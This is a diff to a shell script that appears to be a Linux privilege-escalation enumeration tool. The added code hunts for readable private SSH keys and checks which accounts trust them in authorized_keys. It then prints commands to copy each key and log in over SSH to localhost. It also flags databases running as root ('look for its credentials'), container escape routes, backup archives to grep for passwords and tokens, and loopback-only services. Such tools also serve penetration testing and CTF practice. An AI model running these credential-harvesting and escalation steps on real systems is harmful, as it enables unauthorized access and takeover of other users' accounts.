+        kdir=$(dirname "$kf")
+        kctx=""
+        [ -r "$kdir/config" ] && kctx="
+ssh config next to it: $(grep -iE '^[[:space:]]*(Host|HostName|User|IdentityFile)[[:space:]]' "$kdir/config" 2>/dev/null | tr -s ' \t' ' ' | tr '\n' ';' | cut -c1-200)"
+        # which account trusts this key
+        kacc=""
+        if [ -r "$kf.pub" ]; then
+            kblob=$(awk '{print $2}' "$kf.pub" 2>/dev/null | head -1)
+            [ -n "$kblob" ] && kacc=$(grep -lsF -- "$kblob" /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys \
+                /etc/ssh/authorized_keys/* 2>/dev/null | tr '\n' ' ')
+        fi
+        ksev=HIGH
+        case "$ktype" in *OPENSSH*|*RSA*|*DSA*|*EC*) ;; *) ksev=MED ;; esac
+        [ -n "$kacc" ] && ksev=CRIT
+        add_finding "$ksev" "Readable private key outside ~/.ssh: $kf" \
+            "$(ls -l "$kf" 2>/dev/null)
+type: ${ktype:-unknown}; $kenc${kacc:+
+accepted by: $kacc}$kctx
+$(reuse_hint | sed 's/^Passwords get reused. //')" \
+            "cp $kf /tmp/k && chmod 600 /tmp/k
+ssh-keygen -y -f /tmp/k
+ssh -i /tmp/k <user>@127.0.0.1"
+    done < <(timeout 20 find /opt /srv /var/www /var/backups /var/lib /etc /usr/local /mnt /tmp /var/tmp /home \
+        -maxdepth 6 -type f -readable -size -20k ! -path '/etc/ssl/certs/*' ! -path '/var/lib/dpkg/*' \
+        ! -path '*/node_modules/*' ! -path '/usr/local/lib/scan/*' ! -path '*/testdata/*' ! -path '*/tests/*' \
+        ! -path '*/test/*' ! -path '*/examples/*' ! -path '*/site-packages/*' ! -path '*/dist-packages/*' \
+        ! -path '*/doc/*' ! -path '*/docs/*' ! -path '*/src/*' ! -path '*/third_party/*' ! -path '*/vendor/*' \
+        ! -name '*.go' ! -name '*.py' ! -name '*.js' ! -name '*.md' ! -name '*.txt' ! -name '*.html' ! -name '*.c' \
+        -print0 2>/dev/null \
+        | xargs -0 -r grep -lsI -m1 -E '[-]{5}BEGIN [A-Z ]*PRIVATE KEY[-]{5}' 2>/dev/null | head -12)
+fi
+
+# ====================== SERVICES RUNNING AS ROOT ===================
+# Daemons that should not be root: anything they can be asked to read,
+# write or run happens as root.
+ROOT_DAEMONS=$(ps -eo user=,comm=,args= 2>/dev/null | awk '$1=="root"' \
+    | grep -E ' (mysqld|mariadbd|redis-server|mongod|postgres|memcached|php-fpm[0-9.]*|httpd|apache2|nginx: worker|tomcat|java|node|gunicorn|uwsgi|python[0-9.]*|ruby|perl) ' \
+    | grep -vE 'gtfo-check|nginx: master|apache2 -k|unattended|networkd-dispatcher|/usr/share/|/usr/lib/|/usr/bin/(dbus|cloud)' | cut -c1-170 | head -12)
+if [ -n "$ROOT_DAEMONS" ] && [ "$IS_ROOT" -eq 0 ]; then
+    RD_SEV=MED
+    printf '%s\n' "$ROOT_DAEMONS" | grep -qE ' (mysqld|mariadbd|redis-server|mongod|postgres|memcached|php-fpm[0-9.]*) ' && RD_SEV=HIGH
+    RD_EXTRA=""
+    for pd in /usr/lib/mysql/plugin /usr/lib64/mysql/plugin /usr/lib/x86_64-linux-gnu/mariadb19/plugin; do
+        pw=$(why_writable "$pd") && RD_EXTRA="$RD_EXTRA
+database plugin directory $pd: $pw"
+    done
+    add_finding "$RD_SEV" "Services running as root that normally drop privileges" \
+        "$(printf '%s\n' "$ROOT_DAEMONS" | cap_list 10)$RD_EXTRA
+A database or application server running as root reads, writes and executes as root on behalf
+of whoever can talk to it. Look for its credentials and for how you can reach it." \
+        "ps -eo user,pid,args | grep -E 'mysqld|mariadbd|redis|mongod|postgres|php-fpm|java|node|python' | grep -v grep
+grep -rnE '^(user|bind|port|socket|secure_file_priv|plugin_dir|requirepass)' /etc/mysql /etc/redis 2>/dev/null | head -20"
+fi
+
+# ======================== CONTAINER CONTEXT ========================
+if [ -f /.dockerenv ] || [ -f /run/.containerenv ] || grep -qsE 'docker|lxc|kubepods|containerd|podman' /proc/1/cgroup; then
+    CAPEFF=$(awk '/^CapEff/ {print $2}' /proc/self/status 2>/dev/null)
+    add_finding INFO "This looks like a container" \
+        "markers: $(ls /.dockerenv /run/.containerenv 2>/dev/null | tr '\n' ' ')
+your effective capabilities: ${CAPEFF:-?}
+host paths mounted in: $(grep -E ' /(host|hostfs|mnt/host|rootfs)[ /]' /proc/mounts 2>/dev/null | awk '{print $2}' | tr '\n' ' ')
+Look for mounted runtime sockets, host directories and extra capabilities; those are the ways out." \
+        "cat /proc/1/cgroup
+grep -E 'Cap(Eff|Bnd)' /proc/self/status
+mount | grep -vE 'proc|sysfs|tmpfs|cgroup|devpts|mqueue'"
+fi
+
 # ====================== BACKUPS / INTERESTING ======================
 BACKUPS=$(timeout 20 find /opt /srv /tmp /var/backups /backup /backups /home -maxdepth 4 \
     -type f -size +0c \( -name "*.zip" -o -name "*.tar*" -o -name "*.gz" -o -name "*.bz2" \
@@ -3187,10 +4439,14 @@ if [ -n "$BACKUPS" ]; then
     FIRST=$(echo "$BACKUPS" | head -1)
     add_finding MED "Readable backup files / archives" \
         "$(printf '%s' "$DETAIL" | sed 's/^  //' | cap_list 10)" \
-        "mkdir -p /tmp/ex && cd /tmp/ex
-# pick the right one:
-tar xf $FIRST    # or: unzip $FIRST
-grep -rniE 'passw|secret|token' /tmp/ex | head -20"
+        "# look before unpacking:
+$(case "$(file -b "$FIRST" 2>/dev/null)" in
+    *text*|*script*|*JSON*|*XML*) printf "grep -niE 'passw|secret|token|key' %s | head -20" "$FIRST" ;;
+    *Zip*)   printf 'unzip -l %s' "$FIRST" ;;
+    *gzip*|*bzip2*|*XZ*|*tar*) printf 'tar tf %s | head -40' "$FIRST" ;;
+    *SQLite*) printf 'sqlite3 %s .tables' "$FIRST" ;;
+    *)       printf 'file %s' "$FIRST" ;;
+esac)"
 fi
 
 OTHER_HOME=$(timeout 15 find /home -readable -not -user "$ME" -type f \
@@ -3215,7 +4471,10 @@ done
     "ls -la /opt /srv 2>/dev/null"
 
 # ======================= INTERNAL SERVICES =========================
-if command -v ss &>/dev/null; then
+# Listening on loopback only. ss is missing on minimal installs, so fall
+# back to netstat and then to the kernel's own table.
+LOCAL_PORTS=""
+if command -v ss >/dev/null 2>&1; then
     # -H is missing on older iproute2 (CentOS 7), so strip the header by hand.
     if ss -tlnH >/dev/null 2>&1; then
         SS_RAW=$(ss -tlnH 2>/dev/null)
@@ -3224,6 +4483,14 @@ if command -v ss &>/dev/null; then
     fi
     LOCAL_PORTS=$(printf '%s\n' "$SS_RAW" | awk '{print $4}' \
         | grep -E '^(127\.0\.0\.1|\[::1\]|localhost)' | sed 's/.*://' | sort -un)
+elif command -v netstat >/dev/null 2>&1; then
+    LOCAL_PORTS=$(netstat -tln 2>/dev/null | awk '/^tcp/ {print $4}' \
+        | grep -E '^(127\.|::1|localhost)' | sed 's/.*://' | sort -un)
+elif [ -r /proc/net/tcp ]; then
+    LOCAL_PORTS=$(awk '$4=="0A" {print $2}' /proc/net/tcp 2>/dev/null | grep -i '^0100007F:' | cut -d: -f2 \
+        | while read -r hx; do echo $((16#$hx)); done | sort -un)
+fi
+if [ -n "$LOCAL_PORTS" ]; then
     for port in $LOCAL_PORTS; do
         [ -n "$port" ] || continue
         case "$port" in
